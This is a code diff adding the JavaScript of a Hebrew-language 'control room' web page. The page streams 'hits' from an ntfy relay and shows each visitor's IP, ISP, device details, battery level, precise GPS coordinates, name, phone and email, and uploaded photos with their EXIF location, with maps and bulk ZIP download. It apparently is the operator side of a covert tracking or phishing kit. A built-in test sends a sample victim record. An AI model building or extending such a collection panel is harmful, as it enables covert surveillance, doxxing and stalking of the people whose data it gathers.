+      hrecs.sort(function(a,b){return (a.ts||0)-(b.ts||0)});
+      hrecs.forEach(function(rec){
+        if(!rec||!rec.id||!/^[A-Za-z0-9_-]{1,40}$/.test(rec.id)||byId[rec.id])return;
+        var h={id:rec.id,ts:rec.ts||Math.floor(Date.now()/1000),last:rec.last||rec.ts,visits:rec.visits||1,test:!!rec.test,raw:rec.raw||{},_archived:true};
+        HKEYS.forEach(function(k){if(rec[k]!==undefined)h[k]=rec[k]});
+        if(rec.geo)h.geo=rec.geo;
+        if(rec.contact)h.contact=rec.contact;
+        byId[h.id]=h;hits.push(h);
+      });
+      precs.sort(function(a,b){return ((a.hit&&a.hit.ts)||0)-((b.hit&&b.hit.ts)||0)});
+      precs.forEach(function(rec){
+        var h=byId[rec.hitId];
+        if(!h){
+          h={id:rec.hitId,ts:(rec.hit&&rec.hit.ts)||Math.floor(Date.now()/1000),visits:1,_archived:true,raw:{}};
+          if(rec.hit){h.device=rec.hit.device;h.os=rec.hit.os;h.browser=rec.hit.br;h.from=rec.hit.from}
+          byId[h.id]=h;hits.push(h);
+        }
+        if(!h.photos)h.photos=[];
+        h.photos.push({u:rec.u,n:rec.n,size:rec.size,date:rec.date,lat:rec.lat,lon:rec.lon,cam:rec.cam,_blob:rec.blob,_thumb:URL.createObjectURL(rec.blob)});
+      });
+      hits.sort(function(a,b){return b.ts-a.ts});
+      renderAll();
+    }).catch(function(){});
+  }
+
+  function geoBlock(h){
+    if(!h.geo)return '';
+    var g=h.geo;
+    var maps='https://www.google.com/maps?q='+g.lat+','+g.lon;
+    return '<div class="mapwrap" data-lat="'+esc(g.lat)+'" data-lon="'+esc(g.lon)+'"><div class="tiles"></div><div class="pin"></div><div class="attrib">© Esri</div></div>'+
+      '<div class="acts"><a class="act" target="_blank" rel="noopener" href="'+esc(maps)+'">פתח במפות</a>'+
+      '<button class="act" data-map="1">הצג מפה</button></div>';
+  }
+
+  function card(h){
+    var el=document.createElement('div');
+    el.className='hit'+(h.test?' test':'')+(h._new?' new':'');
+    el.dataset.id=h.id;
+    var where=[h.city,h.country].filter(Boolean).join(', ')||h.from||'—';
+    var last=h.last||h.ts;
+    el.innerHTML=
+      '<div class="h"><span class="t">'+hhmm(h.ts)+'</span>'+
+        '<b>'+esc(where)+'</b><span class="sep"></span>'+
+        (h.test?'<span class="badge">TEST</span>':'')+
+        (h.visits>1?'<span class="badge list">'+h.visits+'×</span>':'')+
+        '<span class="ago" data-ts="'+esc(last)+'">'+ago(last)+'</span></div>'+
+      '<div class="b"><div class="d1">'+esc(h.device||'מכשיר לא ידוע')+'</div>'+
+        '<div class="d2">'+esc([h.os,h.browser].filter(Boolean).join(' · ')||'')+'</div>'+
+        '<div class="meta">'+chips(h)+'</div>'+
+        geoBlock(h)+identity(h)+photoGrid(h)+fieldsBlock(h)+'</div>';
+    return el;
+  }
+
+  function renderAll(){
+    var feed=$('#feed');
+    feed.innerHTML='';
+    hits.forEach(function(h){ feed.appendChild(card(h)) });
+    $('#empty').hidden=hits.length>0;
+    stat();
+  }
+
+  function drawMap(wrap,lat,lon){
+    var tiles=wrap.querySelector('.tiles');
+    var z=17,n=Math.pow(2,z),R=Math.PI/180;
+    var fx=(lon+180)/360*n;
+    var fy=(1-Math.log(Math.tan(lat*R)+1/Math.cos(lat*R))/Math.PI)/2*n;
+    var tx=Math.floor(fx),ty=Math.floor(fy),px=(fx-tx)*256,py=(fy-ty)*256;
+    if(tiles.dataset.done)return;
+    tiles.dataset.done='1';
+    for(var dx=-1;dx<=1;dx++)for(var dy=-1;dy<=1;dy++){
+      var img=document.createElement('img');
+      img.src='https://server.arcgisonline.com/ArcGIS/rest/services/World_Imagery/MapServer/tile/'+z+'/'+(ty+dy)+'/'+(tx+dx);
+      img.style.left=((dx+1)*256)+'px';img.style.top=((dy+1)*256)+'px';
+      img.alt='';
+      tiles.appendChild(img);
+    }
+    var b=wrap.getBoundingClientRect();
+    tiles.style.left=Math.round(b.width/2-(px+256))+'px';
+    tiles.style.top=Math.round(b.height/2-(py+256))+'px';
+  }
+
+  $('#feed').addEventListener('click',function(e){
+    var dl=e.target.closest('[data-dl]');
+    if(dl){
+      e.preventDefault();
+      var dh=dl.closest('.hit'),hh=dh&&byId[dh.dataset.id];
+      var pp=hh&&hh.photos[+dl.dataset.dl];
+      if(pp)savePhoto(pp,hh.id);
+      return;
+    }
+    var ph=e.target.closest('[data-ph]');
+    if(ph){var hit=ph.closest('.hit');if(hit)openLb(hit.dataset.id,+ph.dataset.ph);return}
+    var zp=e.target.closest('[data-zip]');
+    if(zp){var zh=byId[zp.dataset.zip];if(zh)zipPhotos(zh.photos,'captures-'+zh.id+'.zip');return}
+    var cp=e.target.closest('[data-copy]');
+    if(cp){var ch=byId[cp.dataset.copy];if(ch)copyHit(ch);return}
+    var btn=e.target.closest('[data-map]');
+    if(!btn)return;
+    var wrap=btn.closest('.hit').querySelector('.mapwrap');
+    if(!wrap)return;
+    var on=wrap.classList.toggle('on');
+    btn.textContent=on?'הסתר מפה':'הצג מפה';
+    if(on){
+      var r=wrap.getBoundingClientRect();
+      drawMap(wrap,parseFloat(wrap.dataset.lat),parseFloat(wrap.dataset.lon));
+      wrap.scrollIntoView({block:'nearest',behavior:'smooth'});
+    }
+  });
+
+  function ensureHit(hid,ts){
+    var h=byId[hid];
+    if(h)return h;
+    h={id:hid,ts:ts||Math.floor(Date.now()/1000),last:ts||Math.floor(Date.now()/1000),visits:1,_new:true,raw:{}};
+    byId[hid]=h;
+    hits.unshift(h);
+    var el=card(h);
+    $('#feed').prepend(el);
+    $('#empty').hidden=true;
+    setTimeout(function(){ el.classList.remove('new') },4000);
+    stat();
+    return h;
+  }
+
+  function upsert(msg){
+    if(msg.id){ if(seen[msg.id])return; seen[msg.id]=1; }
+    if(typeof msg.time==='number'&&msg.time>lastTime)lastTime=msg.time;
+    var d=null;
+    try{ d=JSON.parse(msg.message) }catch(e){}
+    if(!d){
+      /* a raw file message: recover the visitor id from the attachment name */
+      if(msg.attachment&&safeUrl(msg.attachment.url)){
+        var mm=String(msg.attachment.name||'').match(/^sb_([A-Za-z0-9]{6,14})_/);
+        if(mm){
+          var h0=ensureHit(mm[1],msg.time);
+          addPhoto(h0,{u:msg.attachment.url,n:msg.attachment.name,size:msg.attachment.size},msg.time);
+          refresh(h0.id);
+        }
+      }
+      return;
+    }
+    if(d.dev&&!d.device)d.device=d.dev;
+    if(d.br&&!d.browser)d.browser=d.br;
+    var hid=(typeof d.id==='string'&&/^[A-Za-z0-9_-]{1,40}$/.test(d.id))?d.id:'';
+    if(!hid)return;
+    var h=ensureHit(hid,msg.time||Math.floor(Date.now()/1000));
+    var fresh=false;
+    h.last=Math.max(h.last||0,msg.time||0,h.ts);
+    ['device','os','browser','screen','gpu','lang','tz','ua','from','ip','city','country','isp','net','battery'].forEach(function(k){
+      if(d[k]!==undefined&&d[k]!==null&&d[k]!==''&&d[k]!==h[k]){h[k]=String(d[k]);fresh=true}
+    });
+    ['dpr','cores','mem'].forEach(function(k){
+      if(typeof d[k]==='number'&&d[k]&&d[k]!==h[k]){h[k]=d[k];fresh=true}
+    });
+    if(!h.raw)h.raw={};
+    for(var k in d){var v=d[k];if(v===null||typeof v==='object')continue;h.raw[k]=v}
+    if(d.visits&&d.visits>h.visits){h.visits=d.visits;fresh=true}
+    if(d.test&&!h.test){h.test=true;fresh=true}
+    if(d.geo&&typeof d.geo.lat==='number'&&typeof d.geo.lon==='number'){
+      if(!h.geo){h.geo=d.geo;fresh=true}
+      else if(Math.abs(h.geo.lat-d.geo.lat)>0.0001||Math.abs(h.geo.lon-d.geo.lon)>0.0001){h.geo=d.geo;fresh=true}
+    }
+    if(d.contact){
+      var c=h.contact||{};
+      var changed=false;
+      ['name','tel','email'].forEach(function(k){ if(d.contact[k]&&d.contact[k]!==c[k]){c[k]=d.contact[k];changed=true} });
+      if(changed){h.contact=c;fresh=true}
+    }
+    if(msg.attachment&&safeUrl(msg.attachment.url)){
+      addPhoto(h,{u:msg.attachment.url,n:msg.attachment.name,size:msg.attachment.size},msg.time);
+      fresh=true;
+    }
+    if(Array.isArray(d.photos)){
+      d.photos.forEach(function(p){
+        if(!p||!safeUrl(p.u))return;
+        addPhoto(h,{u:p.u,n:p.n,size:p.size,date:p.date,lat:p.lat,lon:p.lon,cam:p.cam,w:p.w,h:p.h},msg.time);
+        fresh=true;
+      });
+    }
+    if(fresh){
+      var old=document.querySelector('.hit[data-id="'+h.id+'"]');
+      if(old){
+        var nc=card(h);
+        nc.classList.add('flash');
+        old.replaceWith(nc);
+      }
+      stat();
+      dbPutHit(h);
+    }
+  }
+
+  var ctrl=null,retry=800;
+  function status(ok,text){
+    $('#dot').classList.toggle('off',!ok);
+    $('#conn').textContent=text;
+  }
+  function note(t){$('#note').textContent=t}
+
+  async function connect(){
+    if(ctrl)try{ctrl.abort()}catch(e){}
+    ctrl=new AbortController();
+    status(false,'CONNECTING');
+    try{
+      var since=lastTime?String(Math.max(1,lastTime-1)):'all';
+      var res=await fetch(NTFY+'/json?since='+since,{signal:ctrl.signal,cache:'no-store'});
+      if(res.status===429){
+        var ra=parseInt(res.headers.get('Retry-After'),10)||5;
+        retry=Math.min(30000,Math.max(2500,ra*1000));
+        status(false,'WAIT '+Math.round(retry/1000)+'s');
+        setTimeout(connect,retry);
+        return;
+      }
+      if(!res.ok||!res.body)throw new Error('bad');
+      status(true,'LIVE');
+      retry=800;
+      var rd=res.body.getReader(),dec=new TextDecoder(),buf='';
+      for(;;){
+        var r=await rd.read();
+        if(r.done)break;
+        buf+=dec.decode(r.value,{stream:true});
+        var i;
+        while((i=buf.indexOf('\n'))>=0){
+          var line=buf.slice(0,i);buf=buf.slice(i+1);
+          if(!line.trim())continue;
+          try{
+            var m=JSON.parse(line);
+            if(m.event==='message'&&typeof m.message!=='undefined')upsert(m);
+          }catch(e){}
+        }
+      }
+      status(false,'RECONNECTING');
+      retry=Math.min(15000,retry*2);
+      setTimeout(connect,retry);
+    }catch(e){
+      if(e&&e.name==='AbortError')return;
+      status(false,'OFFLINE');
+      setTimeout(connect,retry);
+      retry=Math.min(15000,retry*2);
+    }
+  }
+
+  $('#test').addEventListener('click',function(){
+    var now=new Date();
+    var body={
+      id:'test-'+Math.random().toString(16).slice(2,10),
+      from:'בדיקה',test:true,ts:now.toISOString(),
+      device:'iPhone 15 Pro',os:'iOS 18.2',browser:'Safari',
+      screen:'430x932',dpr:3,gpu:'Apple GPU',cores:6,mem:8,
+      lang:'he-IL',tz:'Asia/Jerusalem',
+      city:'תל אביב',country:'ישראל',ip:'31.154.0.1',isp:'Bezeq',
+      battery:'64% · charging',net:'Wi-Fi · 4G',
+      geo:{lat:32.0853,lon:34.7818,acc:9},
+      contact:{name:'דנה כהן',tel:'052-4412783',email:'dana.c@gmail.com'},
+      visits:2
+    };
+    fetch(NTFY,{method:'POST',body:JSON.stringify(body),headers:{'Content-Type':'text/plain'}})
+      .then(function(r){
+        if(r.status===429)throw new Error('quota');
+        if(!r.ok)throw new Error('http');
+        note('הפגיעה נשלחה. היא תופיע כאן ובדפדפן אחר תוך שניות.');
+      })
+      .catch(function(e){
+        note(e&&e.message==='quota'
+          ?'מכסת הממסר היומית נגמרה (ntfy: 250 הודעות ל-24 שעות לכל IP). נסה שוב מחר או החלף ערוץ עם ?ch=.'
+          :'השליחה נכשלה. בדוק חיבור לאינטרנט.');
+      });
+  });
+
+  $('#zipall').addEventListener('click',function(){
+    var all=[];
+    hits.forEach(function(h){if(h.photos)all=all.concat(h.photos)});
+    zipPhotos(all,'all-photos-'+new Date().toISOString().slice(0,10)+'.zip');
+  });
+  $('#lbX').addEventListener('click',closeLb);
+  $('#lbDl').addEventListener('click',function(e){
+    var p=LB.hit&&LB.hit.photos[LB.i];
+    if(!p||p._blob)return;
+    e.preventDefault();
+    savePhoto(p,LB.hit.id);
+  });
+  $('#lbPrev').addEventListener('click',function(){stepLb(-1)});
+  $('#lbNext').addEventListener('click',function(){stepLb(1)});
+  $('#lb').addEventListener('click',function(e){if(e.target===$('#lb'))closeLb()});
+  document.addEventListener('keydown',function(e){
+    if($('#lb').hidden)return;
+    if(e.key==='Escape')closeLb();
+    else if(e.key==='ArrowLeft')stepLb(1);
+    else if(e.key==='ArrowRight')stepLb(-1);
+  });
+
+  window.__ops={upsert:upsert,card:card,stat:stat,renderAll:renderAll,hits:hits,byId:byId,makeZip:makeZip,zipPhotos:zipPhotos,savePhoto:savePhoto};
+
+  /* live first: a slow or blocked IndexedDB must never stop the control room
+     from hearing the relay. The archive catches up in parallel. */
+  connect();
+  hydrate().then(renderAll).catch(function(){renderAll()});
+  setInterval(function(){
+    document.querySelectorAll('.hit .ago').forEach(function(el){
+      var ts=parseFloat(el.dataset.ts);
+      if(ts)el.textContent=ago(ts);
+    });
+  },15000);
+})();
+</script>
+</body>
+</html>
